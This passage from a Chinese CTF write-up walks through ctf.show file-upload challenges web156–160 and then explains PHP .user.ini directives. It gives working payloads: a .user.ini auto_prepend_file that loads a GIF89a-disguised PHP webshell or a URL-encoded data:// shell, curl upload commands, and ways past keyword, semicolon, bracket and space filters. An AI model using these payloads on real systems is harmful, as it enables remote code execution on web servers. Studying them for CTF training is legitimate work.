+<h3 id="payload-3"><a href="#payload-3" class="headerlink" title="payload"></a>payload</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .user.ini:  auto_prepend_file=1.png</span></span><br><span class="line"><span class="comment"># 1.png（死马 + 通配符）:</span></span><br><span class="line">GIF89a</span><br><span class="line">&lt;?=system(<span class="string">&#x27;cat /var/www/html/flag*&#x27;</span>);</span><br><span class="line"></span><br><span class="line">curl -F <span class="string">&quot;file=@.user.ini;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line">curl -F <span class="string">&quot;file=@1.png;type=image/png&quot;</span>     https://xxx/upload.php</span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/index.php&quot;</span>      <span class="comment"># 点火即出flag</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="原理-3"><a href="#原理-3" class="headerlink" title="原理"></a>原理</h3><ul>
+<li>出题人防御思路进化：154 拦关键词（php字样）→ 155 拦<strong>组合模式</strong>（<code>system($_</code> &#x3D; 万能马指纹）——从”查凶器”进化到”查凶器组合”</li>
+<li>对应的绕过进化：不让从参数取命令 → <strong>命令写死在马里</strong>；flag.php 含 php 被拦 → <strong><code>flag*</code> 通配符</strong>让 shell 去展开，文件名里一个敏感字母都不出现</li>
+<li>web154 总结的”错误码区分防线”（code:2类型&#x2F;code:3内容）在 156 <strong>失效</strong>：内容违规仍报 code:2——<strong>报错文案会撒谎，差量对比不会</strong>。错误文案是参考情报，受控变量比对才是证据</li>
+</ul>
+<h3 id="flag-1"><a href="#flag-1" class="headerlink" title="flag"></a>flag</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ctfshow&#123;d929ccac-69f7-45c5-a97c-52046052e941&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="经验沉淀-3"><a href="#经验沉淀-3" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li>差量探针的完全体：先逐一验证”积木”（<code>&lt;?=</code>✅ <code>system</code>✅ <code>$_GET</code>✅），再二分组合——过滤越复杂，探针投资越值</li>
+<li>死马三件套 <code>cat /var/www/html/flag*</code>：一条命令同时绕开 php 字样 + 取参组合两个拦截面</li>
+<li>大小写不敏感 &#x3D; 所有大小写变体全死路（<code>&lt;?PHP</code> 本题实测被拦，别再试）</li>
+<li>死马牺牲了”传一次任意执行”的便利换入场券——这是内容过滤越严后的必然代价</li>
+<li><strong>双引号 <code>&quot;</code> 也在黑名单</strong>（本人复现时单变量验尸定位）：web156 内容过滤三件套 &#x3D; php字样(不区分大小写) + <code>system($_</code>组合 + <strong>双引号</strong>。线索来自回顾模式识别——所有通过的 payload 无一含双引号；实锤靠”内容只放一个双引号”的纯探针。出题人动机：拦通配符的引号写法 <code>find -name &quot;*flag*&quot;</code>，逼你写 <code>flag\*</code> 转义裸奔</li>
+<li>验尸方法论：<strong>从死法反推死因</strong>——上传被拒(过滤层)&#x2F;白屏500(PHP语法层)&#x2F;没输出(shell语义层)，三种死法对应三个解释器；先列嫌疑 → 单变量探针 → 实锤</li>
+</ul>
+<h2 id="web157：拦分号-破局（2026-11-30）"><a href="#web157：拦分号-破局（2026-11-30）" class="headerlink" title="web157：拦分号 + ?&gt; 破局（2026-11-30）"></a>web157：拦分号 + <code>?&gt;</code> 破局（2026-11-30）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web157</p>
+<h3 id="侦察阶段：状态码会撒谎"><a href="#侦察阶段：状态码会撒谎" class="headerlink" title="侦察阶段：状态码会撒谎"></a>侦察阶段：状态码会撒谎</h3><p>源码泄露路径探测（upload.php.bak&#x2F;<a target="_blank" rel="noopener" href="http://www.zip/">www.zip</a> 等）<strong>全部返回 200</strong>——假阳性！病根是 nginx 配置 <code>try_files $uri $uri/ /index.php</code>：任何不存在的路径都 fallback 到首页，返回 200。<strong>状态码不能当判据，要对比响应内容&#x2F;长度</strong>（真泄露的内容不会和首页一字不差）。</p>
+<h3 id="探针阶段：五发差量-四发-pinpoint"><a href="#探针阶段：五发差量-四发-pinpoint" class="headerlink" title="探针阶段：五发差量 + 四发 pinpoint"></a>探针阶段：五发差量 + 四发 pinpoint</h3><p>第一轮（5发）发现：<code>.user.ini</code> 便签通道<strong>照常放行</strong>（✅落盘）、内容含 auto_prepend_file 不拦、但 web156 的死马 <code>&lt;?=system(&#39;cat /var/www/html/flag*&#39;);</code> <strong>过期被拒</strong>。</p>
+<p>第二轮 pinpoint，五个数据点完美对齐出凶手：</p>
+<table>
+<thead>
+<tr>
+<th>探针</th>
+<th>内容</th>
+<th>含<code>;</code>?</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>p1</td>
+<td><code>&lt;?=</code></td>
+<td>无</td>
+<td>✅</td>
+</tr>
+<tr>
+<td>p2</td>
+<td><code>&lt;?=echo 1;</code></td>
+<td>有</td>
+<td>❌</td>
+</tr>
+<tr>
+<td>p3</td>
+<td><code>system(&#39;...&#39;);</code></td>
+<td>有</td>
+<td>❌</td>
+</tr>
+<tr>
+<td>p4</td>
+<td><code>cat /flag*</code></td>
+<td>无</td>
+<td>✅</td>
+</tr>
+<tr>
+<td>B</td>
+<td><code>&lt;?=system(&#39;...&#39;);</code></td>
+<td>有</td>
+<td>❌</td>
+</tr>
+</tbody></table>
+<p>→ <strong>web157 拦分号 <code>;</code></strong>——出题人思路：”没有分号就没有完整 PHP 语句”。</p>
+<h3 id="死锁与破局"><a href="#死锁与破局" class="headerlink" title="死锁与破局"></a>死锁与破局</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">加分号   → 内容过滤拦（❌ 上传被拒）</span><br><span class="line">不加分号 → PHP 语法拒（❌ Parse error: unexpected end of file, expecting &#x27;,&#x27; or &#x27;;&#x27;)</span><br></pre></td></tr></table></figure>
+
+<p>死锁的钥匙是 <strong><code>?&gt;</code> close tag</strong>：PHP 语法里 close tag 充当语句终结符（合法替代分号），而它本身不含 <code>;</code>、不含 php、不含引号——黑名单三个字都不沾：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">GIF89a</span><br><span class="line"><span class="meta">&lt;?=</span><span class="title function_ invoke__">system</span>(<span class="string">&#x27;cat /var/www/html/flag*&#x27;</span>)<span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>上传 ✅ 落盘，点火 <code>/upload/index.php</code>，三明治结构照旧出 flag。</p>
+<h3 id="payload-4"><a href="#payload-4" class="headerlink" title="payload"></a>payload</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .user.ini:  auto_prepend_file=1.png</span></span><br><span class="line"><span class="comment"># 1.png:      GIF89a（换行）&lt;?=system(&#x27;cat /var/www/html/flag*&#x27;)?&gt;</span></span><br><span class="line"></span><br><span class="line">curl -F <span class="string">&quot;file=@.user.ini;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line">curl -F <span class="string">&quot;file=@1.png;type=image/png&quot;</span>     https://xxx/upload.php</span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/index.php&quot;</span>      <span class="comment"># 点火即flag</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="flag-2"><a href="#flag-2" class="headerlink" title="flag"></a>flag</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ctfshow&#123;ebe19667-a02b-4643-958f-881b0f503158&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="经验沉淀-4"><a href="#经验沉淀-4" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li><strong><code>?&gt;</code> 是分号的完美替身</strong>：close tag 语义上&#x3D;分号，但字符上不沾任何被拦字样——拦 <code>;</code> 的题首选武器</li>
+<li>PHP 语法细节（本次亲身实锤）：<strong>EOF 前的最后一条语句必须有分号</strong>（纯文件结尾不加分号 &#x3D; Parse error）；能替代分号的只有 <code>?&gt;</code></li>
+<li>“会撒谎”系列第三弹：154 报错文案复用撒谎 → 156 错误码伪装撒谎 → 157 <strong>状态码被 fallback 污染撒谎</strong>。判据优先级：差量事实 &gt; 响应内容 &gt; 错误文案 &gt; 状态码</li>
+<li>出题人过滤思路进化路线：152拦MIME → 154拦php字样 → 156拦system($_+双引号 → 157拦分号（从拦”词”到拦”语法结构”）——每一步都在收窄”能写出合法PHP”的空间，但 PHP 的语法灵活性总有缝</li>
+</ul>
+<h2 id="web159：符号级过滤-data-编码便签（2026-12-02）"><a href="#web159：符号级过滤-data-编码便签（2026-12-02）" class="headerlink" title="web159：符号级过滤 + data:&#x2F;&#x2F;编码便签（2026-12-02）"></a>web159：符号级过滤 + data:&#x2F;&#x2F;编码便签（2026-12-02）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web159</p>
+<h3 id="过滤画像（三轮共18发探针钉死）"><a href="#过滤画像（三轮共18发探针钉死）" class="headerlink" title="过滤画像（三轮共18发探针钉死）"></a>过滤画像（三轮共18发探针钉死）</h3><table>
+<thead>
+<tr>
+<th>拦 ❌</th>
+<th>放行 ✅</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>php</code>字样、<code>;</code>、<code>(</code>、<code>)</code>、<code>{</code>、<code>}</code>、反引号、<strong><code>log</code>单词</strong></td>
+<td><code>/</code> <code>,</code> <code>&#39;</code> <code>&quot;</code> <code>$</code> <code>.</code> <code>%</code> <code>:</code> <code>&lt;?=</code> 字母数字 <code>_</code> <code>=</code></td>
+</tr>
+</tbody></table>
+<p>要点：</p>
+<ul>
+<li><strong>括号被拦 &#x3D; 一切函数调用死刑</strong>（system() 写不出），反引号也没了——常规写马全灭</li>
+<li><strong><code>log</code> 被拦</strong>：出题人预判了日志包含方案（&#x2F;var&#x2F;<strong>log</strong>&#x2F; 路径必含此词），提前封死</li>
+<li><code>.</code> 放行（探针 t2 <code>test.log</code> 被拒纯粹因为 log 词——两个嫌疑重叠时必须再分离）</li>
+</ul>
+<h3 id="破局：data-伪协议-URL-编码（马藏进便签）"><a href="#破局：data-伪协议-URL-编码（马藏进便签）" class="headerlink" title="破局：data:&#x2F;&#x2F; 伪协议 + URL 编码（马藏进便签）"></a>破局：data:&#x2F;&#x2F; 伪协议 + URL 编码（马藏进便签）</h3><p>关键洞察：<strong>过滤器查的是字面，PHP 执行走的是语义</strong>。把马整个 URL 编码——<code>(</code> 变成 <code>%28</code>、<code>&lt;?=</code> 变成 <code>%3C%3F%3D</code>——字面上只是字母数字百分号，全过；<code>data://</code> 被 PHP 解析时才解码执行。</p>
+<figure class="highlight ini"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .user.ini（完整内容，一个被拦字符都没有）：</span></span><br><span class="line"><span class="attr">auto_prepend_file</span>=data://text/plain,%<span class="number">3</span>C%<span class="number">3</span>F%<span class="number">3</span>Dsystem%<span class="number">28</span>%<span class="number">27</span>cat%<span class="number">20</span>%<span class="number">2</span>Fvar%<span class="number">2</span>Fwww%<span class="number">2</span>Fhtml%<span class="number">2</span>Fflag%<span class="number">2</span>A%<span class="number">27</span>%<span class="number">29</span>%<span class="number">3</span>F%<span class="number">3</span>E</span><br><span class="line"></span><br><span class="line"><span class="comment"># 解码后 = &lt;?=system(&#x27;cat /var/www/html/flag*&#x27;)?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -F <span class="string">&quot;file=@.user.ini;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/index.php&quot;</span>   <span class="comment"># 点火即flag</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="原理-4"><a href="#原理-4" class="headerlink" title="原理"></a>原理</h3><ul>
+<li><strong>便签角色质变</strong>：153~158 便签只是”指路牌”（指向 1.png，马另传）；159 便签<strong>自己就是 payload 载体</strong>——文件通道被符号过滤锁死，但 data:&#x2F;&#x2F; 让代码走 URL 编码的”集装箱”偷渡进便签</li>
+<li><code>include</code>&#x2F;<code>auto_prepend_file</code> 走 stream wrapper，data:&#x2F;&#x2F; 内容被当 PHP 代码解析执行</li>
+<li><strong>前提：<code>allow_url_include=On</code></strong>（data:&#x2F;&#x2F; 用于 include 需要它）——本题容器开着；若被关，报错 “URL file-access is disabled”</li>
+<li>输出无 GIF89a 层（马不在 png 里）；flag 双 echo 依旧（<code>&lt;?=</code> 的 system 返回值再输出）</li>
+</ul>
+<h3 id="经验沉淀-5"><a href="#经验沉淀-5" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li><strong>URL 编码是字面过滤的天敌</strong>：过滤发生在”文本层”，解码发生在”执行层”，两层之间就是走私通道（与命令执行的编码绕过、154 的 <code>&lt;?=</code> 同一哲学）</li>
+<li>探针设计教训：<code>test.log</code> 同时含 <code>.</code> 和 <code>log</code> 两个嫌疑 → 结论模糊，必须补发单变量探针分离——<strong>一发探针只背一个锅</strong></li>
+<li>便签覆盖上传后立即生效没等 300 秒——因为旧便签从未被访问触发过（缓存只在第一次 prepend 读取时生成）；若已触发过，覆盖后需等 TTL</li>
+<li><code>log</code> 被拦是出题人的”预判封堵”：当你发现某个方案的关键词被精准拦截，说明出题人熟悉该方案——换赛道，别硬撞</li>
+</ul>
+<h2 id="web160：图片头校验-data-编码便签接力（2026-12-03）"><a href="#web160：图片头校验-data-编码便签接力（2026-12-03）" class="headerlink" title="web160：图片头校验 + data:&#x2F;&#x2F;编码便签接力（2026-12-03）"></a>web160：图片头校验 + data:&#x2F;&#x2F;编码便签接力（2026-12-03）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web160（系列最难关之一）</p>
+<h3 id="过滤画像（30-发探针测绘）"><a href="#过滤画像（30-发探针测绘）" class="headerlink" title="过滤画像（30+发探针测绘）"></a>过滤画像（30+发探针测绘）</h3><table>
+<thead>
+<tr>
+<th>类别</th>
+<th>拦 ❌</th>
+<th>放行 ✅</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>词</td>
+<td><code>php</code>、<code>log</code></td>
+<td>data(存疑,见下)、system、cat、flag</td>
+</tr>
+<tr>
+<td>符号</td>
+<td><code>(</code> <code>)</code> <code>{</code> <code>}</code> <code>`</code> <code>;</code> <strong>空格</strong></td>
+<td><code>%</code> <code>:</code> <code>/</code> <code>.</code> <code>&#39;</code> <code>&quot;</code> <code>$</code> <code>\</code> <code>&lt;?=</code> <code>?&gt;</code> <code>*</code> <strong>Tab</strong></td>
+</tr>
+<tr>
+<td>内容形态</td>
+<td><strong>高位二进制字节</strong>（真PNG反而死）、NUL、<strong>过短文件</strong>（8字节裸GIF89a被拒）</td>
+<td>GIF89a头+足够长度的文本</td>
+</tr>
+<tr>
+<td>文件名</td>
+<td>—</td>
+<td><strong><code>.user.ini</code> 不拦！</strong>（ini后缀、点开头均不拦——曾被误判）</td>
+</tr>
+</tbody></table>
+<h3 id="两次误判与修正（探针方法论的反面教材）"><a href="#两次误判与修正（探针方法论的反面教材）" class="headerlink" title="两次误判与修正（探针方法论的反面教材）"></a>两次误判与修正（探针方法论的反面教材）</h3><ol>
+<li><strong>误判”ini后缀被拦”</strong>：x1(<code>test.ini</code>)&#x2F;x2(<code>.x2hide.png</code>)&#x2F;w2(<code>.user.ini</code>+<code>GIF89a</code>) 全被拒 → 我归因文件名。实锤翻案：用户手动上传的 <code>.user.ini</code>（内容带完整GIF89a头+两行）<strong>成功落盘</strong>（GET &#x2F;upload&#x2F;.user.ini 200实锤）→ 死因是<strong>内容</strong>（8字节过短&#x2F;图片校验不过），不是文件名！</li>
+<li><strong>误判”data编码被拦”</strong>：w1 死因同上——没带 GIF89a 头。带头重传即过。</li>
+</ol>
+<ul>
+<li>教训：<strong>探针被拒时，先检查探针自身是否符合已确认的”放行形态”（如图片头），再归因新变量</strong>——对照组不干净，结论全错。</li>
+</ul>
+<h3 id="乌龙插曲：hack-png-事件（机制通、弹药哑）"><a href="#乌龙插曲：hack-png-事件（机制通、弹药哑）" class="headerlink" title="乌龙插曲：hack.png 事件（机制通、弹药哑）"></a>乌龙插曲：hack.png 事件（机制通、弹药哑）</h3><p>用户先注入了便签 <code>auto_prepend_file=hack.png</code>，hack.png 内容 &#x3D; <code>GIF\r\n</code> + data编码串。点火输出 <code>GIF\ndata://...nothing here</code>——<strong>prepend 机制全程在工作</strong>，但 hack.png 里没有任何 <code>&lt;?</code> 标签，PHP 把它当纯文本原样输出。</p>
+<ul>
+<li><strong>关键认知：<code>data://</code> 编码只有写在便签的 <code>auto_prepend_file=</code> 值上才会被 PHP 解码执行；写进普通文件就是一串死文本</strong></li>
+<li>顺带破案”输出GIF被截断”之谜：不是 PHP 吞字符，是文件头本来就只有 <code>GIF</code> 三个字母</li>
+</ul>
+<h3 id="最终-payload（便签即马，一步到位）"><a href="#最终-payload（便签即马，一步到位）" class="headerlink" title="最终 payload（便签即马，一步到位）"></a>最终 payload（便签即马，一步到位）</h3><figure class="highlight ini"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .user.ini 完整内容（GIF89a头过图片校验 + data编码马藏在值里）：</span></span><br><span class="line">GIF89a</span><br><span class="line"><span class="attr">auto_prepend_file</span>=data://text/plain,%<span class="number">3</span>C%<span class="number">3</span>F%<span class="number">3</span>Dsystem%<span class="number">28</span>%<span class="number">27</span>cat%<span class="number">20</span>%<span class="number">2</span>Fvar%<span class="number">2</span>Fwww%<span class="number">2</span>Fhtml%<span class="number">2</span>Fflag%<span class="number">2</span>A%<span class="number">27</span>%<span class="number">29</span>%<span class="number">3</span>F%<span class="number">3</span>E</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -F <span class="string">&quot;file=@.user.ini;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/index.php&quot;</span>   <span class="comment"># 点火即flag</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="原理-5"><a href="#原理-5" class="headerlink" title="原理"></a>原理</h3><ul>
+<li>覆盖已生效的 .user.ini 后<strong>需等 300s 缓存过期</strong>（user_ini.cache_ttl）——本次实测：覆盖后第一次点火还是旧便签 prepend 的文本输出，几分钟后新便签接管，flag 出现。<strong>“改了没生效”≠”改错了”，先想缓存</strong></li>
+<li>空格被拦但 <strong>Tab 放行</strong>（shell 同认 Tab 为分隔符）；括号被拦则函数调用全灭——data:&#x2F;&#x2F; 编码让”括号”以 %28 形态偷渡，在 PHP 解码层才还原</li>
+<li>拦截网再密，<strong>便签值→data:&#x2F;&#x2F;→URL解码→执行</strong>这条语义通道只查了字面层</li>
+</ul>
+<h3 id="flag-3"><a href="#flag-3" class="headerlink" title="flag"></a>flag</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ctfshow&#123;0d2a1a02-1da5-43d8-8854-73c82fc862a5&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="经验沉淀-6"><a href="#经验沉淀-6" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li><strong>30+发探针不如一个活体样本</strong>：用户成功上传的便签（GET 可下载）直接推翻了我的文件名黑名单假设——黑盒测绘时，<strong>服务器上已存在的成功文件是最强证据</strong>，记得下载对比</li>
+<li>data:&#x2F;&#x2F; 便签的适用边界：值被 PHP 当 stream 解析才解码；配合 GIF89a 头过图片校验；<code>allow_url_include=On</code> 是前提（ctf.show 容器默认开）</li>
+<li>遗留悬案：hack.png 的 <code>GIF\r\n</code> 头（非法GIF）能过、<code>GIF89a\r\n</code>(8字节) 被拒——图片校验的确切实现（长度阈值?行数?）未钉死，不影响解题但值得回味</li>
+</ul>
+<hr>
+<h1 id="四、背景知识专题：从一张便签到立法权——-user-ini-彻底理解"><a href="#四、背景知识专题：从一张便签到立法权——-user-ini-彻底理解" class="headerlink" title="四、背景知识专题：从一张便签到立法权——.user.ini 彻底理解"></a>四、背景知识专题：从一张便签到立法权——.user.ini 彻底理解</h1><blockquote>
+<p>web153 的背景补课，由内而外展开：INI 是什么 → PHP 的两张便签 → 指令等级体系 → 常用指令 → 武器化 → 其他语言有没有。</p>
+</blockquote>
+<h2 id="4-1-INI：程序的”设置便签”"><a href="#4-1-INI：程序的”设置便签”" class="headerlink" title="4.1 INI：程序的”设置便签”"></a>4.1 INI：程序的”设置便签”</h2><p>INI（INItialize）是最古老的<strong>纯文本配置格式</strong>，80 年代 Windows 就在用。<code>C:\Windows\win.ini</code> 至今还在（7 行，兼容老软件），语法全部家当就三种：</p>
+<figure class="highlight ini"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">; for 16-bit app support   ← 分号 = 注释，程序无视</span></span><br><span class="line"><span class="section">[fonts]</span>                    ← 方括号 = 分组标题（章节名）</span><br><span class="line"><span class="section">[Mail]</span></span><br><span class="line"><span class="attr">MAPI</span>=<span class="number">1</span>                     ← 键 = 值，唯一真正干活的语法</span><br></pre></td></tr></table></figure>
+
+<p><strong>为什么会有配置文件这种东西</strong>：程序代码写好就定死了，但很多行为不该写死（音量、分辨率、上传大小限制）。于是程序员在代码里写一句”启动时读一下旁边那张 xxx.ini 便签，上面写啥我照做”。便签是纯文本，记事本就能改——<strong>改一行字、重启程序、行为就变</strong>，全程不碰代码。</p>
+<p>生活实例：PC 游戏目录里的 <code>config.ini</code>&#x2F;<code>settings.ini</code>（分辨率、画质、按键），各种老软件绿色版目录里的 ini。共同特点：<strong>纯声明、不含可执行代码</strong>——所以人人觉得它无害，黑名单也容易忘了防它。</p>
+<h2 id="4-2-PHP-的两张便签：php-ini-与-user-ini"><a href="#4-2-PHP-的两张便签：php-ini-与-user-ini" class="headerlink" title="4.2 PHP 的两张便签：php.ini 与 .user.ini"></a>4.2 PHP 的两张便签：php.ini 与 .user.ini</h2><table>
+<thead>
+<tr>
+<th></th>
+<th>php.ini</th>
+<th>.user.ini</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>角色</td>
+<td><strong>全局总账本</strong></td>
+<td><strong>某个文件夹的房间便签</strong></td>
+</tr>
+<tr>
+<td>谁读</td>
+<td>php-fpm 进程启动时读一次</td>
+<td>PHP 每次执行该目录脚本前都看</td>
+</tr>
+<tr>
+<td>改动生效</td>
+<td>要重启服务</td>
+<td>立即（缓存 TTL 内除外）</td>
+</tr>
+<tr>
+<td>谁能改</td>
+<td>服务器管理员</td>
+<td>网站目录的拥有者（&#x3D;能写文件的人，包括我们）</td>
+</tr>
+</tbody></table>
+<p>.user.ini 诞生的背景是<strong>虚拟主机</strong>：一台服务器住几十个网站，租户没权限动总账本、更没权限重启服务，PHP 就说”你们在自己房间里贴便签吧”。</p>
+<p><strong>生效条件（不是所有 PHP 都认它）</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>PHP 运行方式</th>
+<th>.user.ini</th>
+<th>目录级配置靠谁</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>php-fpm &#x2F; CGI（Nginx 搭档，现代主流，CTF 容器全是）</td>
+<td>✅</td>
+<td>.user.ini</td>
+</tr>
+<tr>
+<td>mod_php（PHP 嵌进 Apache 进程，老式）</td>
+<td>❌ 不读</td>
+<td><code>.htaccess</code> 里写 <code>php_value</code></td>
+</tr>
+<tr>
+<td>CLI（命令行 <code>php xxx.php</code>）</td>
+<td>❌</td>
+<td>只有全局 php.ini</td>
+</tr>
+</tbody></table>
+<p>总开关：全局 php.ini 的 <code>user_ini.filename</code>（默认 <code>.user.ini</code>），设成空则整个机制关闭。<br>缓存：读一次记 <code>user_ini.cache_ttl</code> 秒（默认 300）——坑只在<strong>修改已生效的便签</strong>时出现，首次上传立即生效。</p>
+<h2 id="4-3-便签不能乱写：指令的四档等级"><a href="#4-3-便签不能乱写：指令的四档等级" class="headerlink" title="4.3 便签不能乱写：指令的四档等级"></a>4.3 便签不能乱写：指令的四档等级</h2><p>先摆正一个概念：<strong>php.ini 本身不是”系统级”，它只是总账本</strong>；”级别”是<strong>每条指令自己的属性</strong>——PHP 官方给每条指令标了”允许在哪儿改”，共四档：</p>
+<table>
+<thead>
+<tr>
+<th>等级</th>
+<th>能在哪改</th>
+<th>例子</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>PHP_INI_SYSTEM</code></td>
+<td>只能 php.ini，改了要重启</td>
+<td><code>disable_functions</code>、<code>short_open_tag</code>、<code>allow_url_include</code></td>
+</tr>
+<tr>
+<td><code>PHP_INI_PERDIR</code></td>
+<td>php.ini &#x2F; .htaccess &#x2F; .user.ini</td>
+<td><code>auto_prepend_file</code>、<code>upload_max_filesize</code></td>
+</tr>
+<tr>
+<td><code>PHP_INI_USER</code></td>
+<td>以上全部 + 代码运行时</td>
+<td><code>precision</code></td>
+</tr>
+<tr>
+<td><code>PHP_INI_ALL</code></td>
+<td>哪都能改</td>
+<td><code>memory_limit</code>、<code>display_errors</code>、<code>error_reporting</code></td>
+</tr>
+</tbody></table>
+<p>所以 <strong>.user.ini 只能覆盖后三档</strong>；SYSTEM 档写进去也是废纸（想用便签解锁 disable_functions？没门）。</p>
+<h2 id="4-4-指令是预定义的，一个都不能发明"><a href="#4-4-指令是预定义的，一个都不能发明" class="headerlink" title="4.4 指令是预定义的，一个都不能发明"></a>4.4 指令是预定义的，一个都不能发明</h2><p>ini 里写的不叫”函数”，叫<strong>配置指令（directive）</strong>，格式永远 <code>指令名 = 值</code>。每个指令的名字、含义、默认值、可改等级都写死在 PHP 源码里，官方总表：</p>
+<blockquote>
+<p><a target="_blank" rel="noopener" href="https://www.php.net/manual/zh/ini.list.php">https://www.php.net/manual/zh/ini.list.php</a> （每条都有”可修改范围”列）</p>
+</blockquote>
+<p>写个 <code>my_hack = 1</code> 进去 PHP 只会无视——它只认识表里的名字。</p>
+<p><strong>第一组：.user.ini 里真正常见的（目录级可改）</strong></p>
+<table>
+<thead>
+<tr>
+<th>指令</th>
+<th>默认</th>
+<th>干什么</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>auto_prepend_file</code></td>
+<td>无</td>
+<td>执行本目录任何脚本<strong>前</strong>先 include 某文件 ← <strong>CTF 主角</strong></td>
+</tr>
+<tr>
+<td><code>auto_append_file</code></td>
+<td>无</td>
+<td>执行<strong>完</strong>再 include（统计代码、收尾）</td>
+</tr>
+<tr>
+<td><code>upload_max_filesize</code></td>
+<td>2M</td>
+<td>单文件上传上限</td>
+</tr>
+<tr>
+<td><code>post_max_size</code></td>
+<td>8M</td>
+<td>整个 POST 体上限（须 ≥ 上一项）</td>
+</tr>
+<tr>
+<td><code>memory_limit</code></td>
+<td>128M</td>
+<td>单脚本内存上限</td>
+</tr>
+<tr>
+<td><code>max_execution_time</code></td>
+<td>30</td>
+<td>超时秒数</td>
+</tr>
+<tr>
+<td><code>display_errors</code></td>
+<td>On(开发)</td>
+<td>报错打不打印到页面（生产泄露信息的元凶）</td>
+</tr>
+<tr>
+<td><code>error_reporting</code></td>
+<td>E_ALL</td>
+<td>报哪些级别的错</td>
+</tr>
+<tr>
+<td><code>date.timezone</code></td>
+<td>无</td>
+<td>时区</td>
+</tr>
+<tr>
+<td><code>open_basedir</code></td>
+<td>无</td>
+<td><strong>防御向</strong>：锁死 PHP 可读目录（虚拟主机防租户互偷文件）</td>
+</tr>
+</tbody></table>
+<p>一张正经便签长这样：</p>
+<figure class="highlight ini"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">; 某网站 admin 目录的 .user.ini</span></span><br><span class="line"><span class="attr">upload_max_filesize</span> = <span class="number">50</span>M</span><br><span class="line"><span class="attr">post_max_size</span> = <span class="number">60</span>M</span><br><span class="line"><span class="attr">memory_limit</span> = <span class="number">256</span>M</span><br><span class="line"><span class="attr">display_errors</span> = <span class="literal">Off</span></span><br><span class="line"><span class="attr">auto_prepend_file</span> = auth_check.php   <span class="comment">; 每个页面先过登录检查</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>第二组：改不动但该认识的（SYSTEM 级）</strong></p>
+<table>
+<thead>
+<tr>
+<th>指令</th>
+<th>为什么值得认识</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>disable_functions</code></td>
+<td>禁 system&#x2F;exec 等——<strong>便签解锁不了</strong>，”传了马却执行不了命令”的题要另找出路</td>
+</tr>
+<tr>
+<td><code>allow_url_include</code></td>
+<td>能否 include 远程 http:&#x2F;&#x2F; 文件——文件包含题命门</td>
+</tr>
+<tr>
+<td><code>short_open_tag</code></td>
+<td><code>&lt;?</code> 短标签开关——解释了为什么 <code>&lt;?=</code> 永远能用而 <code>&lt;?</code> 看环境</td>
+</tr>
+<tr>
